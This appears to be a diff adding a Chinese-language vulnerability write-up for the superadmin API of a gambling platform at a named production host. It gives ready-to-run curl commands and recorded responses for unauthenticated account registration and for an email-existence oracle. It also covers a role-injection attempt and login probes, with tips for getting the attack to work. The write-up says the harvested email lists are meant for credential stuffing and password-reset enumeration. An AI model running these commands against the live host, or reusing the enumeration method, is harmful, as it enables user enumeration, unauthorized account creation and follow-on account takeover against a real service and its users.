@@ -1,0 +1,89 @@
+# NN88 超管控制台 API 未授权开放注册 + 邮箱存在性 oracle
+
+## 资产画像
+- 主机：`nn88-prod-api.88niuniu.club` → `13.140.64.112:443`
+- 栈：nginx 前置 + NestJS（错误信封 `{"message","statusCode"}`；鉴权错误为 `401 [2001] Missing bearer token`）
+- 角色：NN88 多租户白标博彩的 **超管控制台后端**（同主机 `/admin/*` 全部要求 bearer token）
+- 特殊性：`POST /auth/register` **不在任何前端 SPA 的调用契约里**，属非预期暴露的路由
+
+## 前置条件
+- 能直连 443（本机有系统代理时 `--noproxy '*'`）
+- 无需任何凭据、无需 Cookie、无需验证码
+- 需要一个能收信/可弃用的邮箱（自建号不需要收信，但会占用该邮箱）
+
+## 复现（curl）
+
+### 1) 未授权建号 —— 201 空体
+```bash
+curl -sk --noproxy '*' -i -X POST 'https://nn88-prod-api.88niuniu.club/auth/register' \
+  -H 'Content-Type: application/json' \
+  -H 'User-Agent: ARTEX_UA' \
+  --data '{"email":"artex-probe-7c1d@example.com","password":"Artex!Probe#2026x"}'
+```
+实测响应：
+```
+HTTP/2 201
+content-length: 0
+（无 Set-Cookie、无 token、无 body）
+```
+
+### 2) 邮箱存在性 oracle —— 同邮箱重放
+```bash
+curl -sk --noproxy '*' -i -X POST 'https://nn88-prod-api.88niuniu.club/auth/register' \
+  -H 'Content-Type: application/json' \
+  --data '{"email":"artex-probe-7c1d@example.com","password":"Artex!Probe#2026x"}'
+```
+实测响应：
+```
+HTTP/2 400
+{"message":"Your email is already registered","error":"Bad Request","statusCode":400}
+```
+判据：
+| 响应 | 含义 |
+|---|---|
+| `201` + 0 字节 | 邮箱未注册（且本次真的注册成功） |
+| `400` + `Your email is already registered` | 邮箱已注册 → 枚举命中 |
+
+无验证码、无邮箱核验、连续多次注册未见可见频控。
+
+### 3) DTO 白名单：注册不能注入角色
+```bash
+--data '{"email":"artex-probe-role1@example.com","password":"Artex!Probe#2026r","role":"SUPER_ADMIN","staffRoleId":1}'
+```
+实测：`HTTP/2 201`，`role` / `staffRoleId` 被静默忽略（字段丢弃而非报错）。
+
+### 4) 自建号登录 —— 401（本路线的边界）
+```bash
+curl -sk --noproxy '*' -i -X POST 'https://nn88-prod-api.88niuniu.club/user/login' \
+  -H 'Content-Type: application/json' \
+  --data '{"email":"artex-probe-7c1d@example.com","password":"Artex!Probe#2026x"}'
+# HTTP/2 401 {"message":"Unauthorized","statusCode":401}
+
+curl -sk -X POST 'https://nn88-prod-api.88niuniu.club/auth/login' \
+  -H 'Content-Type: application/json' \
+  --data '{"phone":"+60123456780","password":"Artex!Probe#2026x"}'
+# 同样 401
+```
+
+### 5) 对照实验（确认真的是「只有注册没守卫」）
+```bash
+# 登录面是手机号 + 马来区号
+curl -sk -X POST 'https://nn88-prod-api.88niuniu.club/auth/login' \
+  -H 'Content-Type: application/json' --data '{}'
+# 400 ["phone must use the +60 country code"]
+
+# 管理面全量要求 token
+curl -sk -i 'https://nn88-prod-api.88niuniu.club/admin/users'
+# 401 [2001] Missing bearer token
+```
+
+## 结论与影响边界
+- 确认：`/auth/register` 无鉴权守卫即可写库建号；错误信息构成**任意邮箱的账号存在性 oracle**；DTO 白名单挡住角色注入。
+- 未达成：自建账号在 `/user/login`（邮箱）与 `/auth/login`（+60 手机）均 401，**未取得任何会话**，因此本漏洞不能直接进后台。自建账号大概率落在玩家/普通用户表，而控制台账号走的是另一套入口与凭据体系（登录面只认 +60 手机号即证据）。
+- 实际价值：确认该主机即为超管 API 资产面；可批量产出已注册邮箱清单，供后续撞库、找回口令（resetPassVerify 三态枚举）、邀请/邮件类滥用；注册面自身不是后台入口。
+
+## 常见失败原因
+- Host 头写错 → 落到默认 vhost/别的租户。
+- 走系统代理 → 落到另一边缘返回 502 或 HTML 代理页（判据看 Content-Type 与 JSON 信封）。
+- 租户/品牌不同 → 201 可能带 pending 提示而非空体，或注册被关闭（403/404）。
+- 弱口令策略 → 400 但 `message` 不是 `already registered`，别当枚举命中。
